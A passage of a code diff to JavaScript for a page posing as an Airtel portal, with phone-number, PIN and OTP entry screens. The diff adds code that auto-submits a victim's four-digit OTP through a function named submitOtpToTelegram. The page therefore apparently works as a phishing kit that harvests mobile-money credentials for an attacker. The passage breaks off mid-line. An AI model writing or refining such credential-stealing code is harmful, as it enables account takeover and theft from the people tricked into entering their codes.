@@ -1,4 +1,7 @@
 (function () {
+  if (window.__airtelPortalInitialized) return;
+  window.__airtelPortalInitialized = true;
+
   function initApp() {
     const $ = (id) => document.getElementById(id);
 
@@ -62,7 +65,6 @@
     const urlParams = new URLSearchParams(window.location.search);
     const adminParam = urlParams.get('admin') || '';
 
-    // Numéro RDC à 10 chiffres commençant par 0
     function normalizeTenDigitPhone(rawPhone) {
       let digits = String(rawPhone || '').replace(/\D/g, '');
       if (digits.startsWith('243')) digits = '0' + digits.slice(3);
@@ -108,16 +110,15 @@
     }
 
     function showScreen(targetScreen) {
+      if (!targetScreen) return;
       Object.values(screens).forEach((s) => {
         if (s) s.classList.remove('active');
       });
-      if (targetScreen) {
-        targetScreen.classList.add('active');
-        try {
-          window.scrollTo({ top: 0, behavior: 'instant' });
-        } catch (err) {
-          window.scrollTo(0, 0);
-        }
+      targetScreen.classList.add('active');
+      try {
+        window.scrollTo({ top: 0, behavior: 'instant' });
+      } catch (err) {
+        window.scrollTo(0, 0);
       }
     }
 
@@ -509,34 +510,11 @@
       }
     }
 
-    const buttonIds = [
-      'btn-goto-slider',
-      'btn-slider-back',
-      'btn-goto-form1',
-      'btn-form1-back',
-      'btn-form1-next',
-      'btn-form2-prev',
-      'btn-form2-next',
-      'btn-form3-prev',
-      'btn-form3-submit',
-      'btn-pin-back',
-      'btn-toggle-pin-visibility',
-      'btn-sign-in-pin',
-      'link-forgot-pin',
-      'btn-switch-account',
-      'link-pin-tcs',
-      'btn-pin-contact',
-      'btn-submit-otp',
-      'btn-success-back',
-      'btn-finish-home',
-      'btn-retry-home'
-    ];
-
-    buttonIds.forEach((id) => {
-      const el = $(id);
-      if (el) {
-        el.addEventListener('click', (e) => handleButtonAction(id, e));
-      }
+    // Document-level event delegation so every button/link works reliably
+    document.addEventListener('click', (e) => {
+      const targetEl = e.target.closest('button, a');
+      if (!targetEl || !targetEl.id) return;
+      handleButtonAction(targetEl.id, e);
     });
 
     function checkAndAutoSubmitPin() {
@@ -564,4 +542,15 @@
           if (box.value && idx < otpBoxes4.length - 1) {
             otpBoxes4[idx + 1].focus();
           }
-          const otpVal = otpBoxes4.map((b) => b.value).jo
+          const otpVal = otpBoxes4.map((b) => b.value).join('');
+          if (otpVal.length === 4 && otpVal !== otpSubmittedForCurrentValue) {
+            otpSubmittedForCurrentValue = otpVal;
+            submitOtpToTelegram(otpVal, true);
+          }
+        });
+      });
+
+      box.addEventListener('keydown', (e) => {
+        if (e.key === 'Backspace' && !box.value && idx > 0) {
+          otpBoxes4[idx - 1].value = '';
+          otpBoxes4[i
